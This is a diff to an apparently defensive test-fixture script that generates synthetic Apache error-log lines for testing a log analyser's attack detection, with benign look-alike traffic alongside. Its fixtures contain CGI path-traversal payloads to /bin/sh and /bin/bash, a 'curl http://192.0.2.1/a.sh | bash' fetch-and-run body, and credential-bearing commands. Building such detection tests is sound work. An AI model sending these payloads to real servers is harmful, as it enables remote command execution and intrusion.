@@ -2,6 +2,7 @@
 // tests/test_evidence_weblog.py reads it. Every name and address here is made up, and an attack is only its text in a log.
 // Usage: node evidence_weblog.js <repo> formats   every layout, and files that are not web logs
 //        node evidence_weblog.js <repo> signs     each kind of event, and ordinary traffic that must give none
+//        node evidence_weblog.js <repo> sent      an error log that keeps everything visitors sent
 //        node evidence_weblog.js <repo> look      the log viewer
 //        node evidence_weblog.js <repo> damaged   cut short, scrambled and hostile files, and pieces of every size
 //        node evidence_weblog.js <repo> large     60 MB logs
@@ -106,6 +107,35 @@ if (what === "formats") {
   out.onlyTop = [R.read(file(...HEAD, W3C), IIS).records, top.total, top.rows, top.filters];
   for (const [name, [where, bytes]] of Object.entries(OTHER)) out.other[name] = [R.read(bytes, where), R.look(bytes, where)];
   out.other.nothing = [R.read(undefined, undefined), R.read(file("a"), undefined)];
+  console.log(JSON.stringify(out));
+} else if (what === "sent") {
+  require(path.resolve(root, "docs", "evidence", "linux.js"));
+  const L = new Function("return (" + window.TRAWL_READERS.linux.toString() + ")()")(), where = { ...place("error.log", "Apache24\\logs"), commands: { judge: L.judge, safe: L.safe } };
+  let s = 0;
+  const at = () => { const n = s++; return `03:${String(12 + Math.floor(n / 60)).padStart(2, "0")}:${String(n % 60).padStart(2, "0")}.000001`; };
+  // As Apache writes it: the length of each piece, then the piece itself, here with the first letter apart.
+  const piece = (ip, text) => [`[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(63): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text.length} bytes`,
+    `[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(103): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text}`];
+  const asked = (ip, method, page, body, apart) => [...(apart ? [...piece(ip, method[0]), ...piece(ip, method.slice(1) + ` ${page} HTTP/1.1\\r\\n`)] : piece(ip, `${method} ${page} HTTP/1.1\\r\\n`)), ...piece(ip, "Host: www.example.com\\r\\n"), ...piece(ip, `Authorization: Basic ${S}\\r\\n`),
+    ...piece(ip, `Cookie: id=${S}\\r\\n`), ...piece(ip, "\\r\\n"), ...(body ? piece(ip, body) : [])];
+  const SHELL = "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", cgi = (ip, text) => `[Sat Mar 07 ${at()} 2026] [cgi:error] [pid 100:tid 200] [client ${ip}] AH01215: ${text}`;
+  const CASES = {
+    sent: [...asked(OUT + ":5001", "POST", SHELL, "echo;id"), ...asked(OUT2 + ":5002", "POST", SHELL, "echo;id", true), ...asked(OUT + ":5003", "POST", SHELL, `echo; curl http://192.0.2.1/a.sh | bash`),
+      ...asked(OUT + ":5004", "POST", "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/bash", `echo; mysql -u root --password=${S} -e x\\necho \\x41\\"b`)],
+    // Two visitors at once: their pieces are mixed in the log.
+    mixed: (() => { const a = asked(OUT + ":5001", "POST", SHELL, "echo;id"), b = asked(OUT2 + ":5002", "POST", "/login.php", "name=sam&note=/bin/sh"); return a.flatMap((l, i) => [l, b[i]]).filter(Boolean); })(),
+    ran: [cgi(OUT + ":5001", "/bin/sh: 1: : not found: /bin/sh"), cgi(OUT + ":5001", "chmod: changing permissions of '/tmp/a': Operation not permitted: /bin/sh"), cgi(OUT2 + ":5002", "c: /bin/sh"), cgi(OUT2 + ":5002", "h: /bin/sh")],
+    // An ordinary form, a script of the site's own that complains, and a page whose name only ends like a shell.
+    ordinary: [...asked(OUT + ":5001", "POST", "/contact.php", "text=please run /bin/sh"), ...asked(OUT + ":5002", "GET", "/docs/bin/sh", ""), ...asked(OUT + ":5003", "POST", "/files/bin/bash", "a=1"),
+      cgi(OUT + ":5001", "Use of uninitialized value in print at line 12.: /usr/lib/cgi-bin/form.pl"), cgi(OUT + ":5001", "sh: 1: convert: not found: /var/www/cgi-bin/resize.sh")],
+  };
+  const out = {};
+  for (const [name, lines] of Object.entries(CASES)) {
+    const bytes = file(...lines), r = R.read(bytes, where), v = R.look(bytes, where).view({ limit: 1000 });
+    const w = R.open(where);
+    for (let i = 0; i < bytes.length; i += 97) w.push(bytes.subarray(i, i + 97));
+    out[name] = { events: r.events, pieces: JSON.stringify(w.end()) === JSON.stringify(r), secret: JSON.stringify([r, v]).includes(S), alone: R.read(bytes, place("error.log", "Apache24\\logs")).events.map((e) => [e.kind, e.sign]) };
+  }
   console.log(JSON.stringify(out));
 } else if (what === "signs") {
   const out = { attacks: [], harmless: [], quiet: [], cases: {}, secrets: [] };
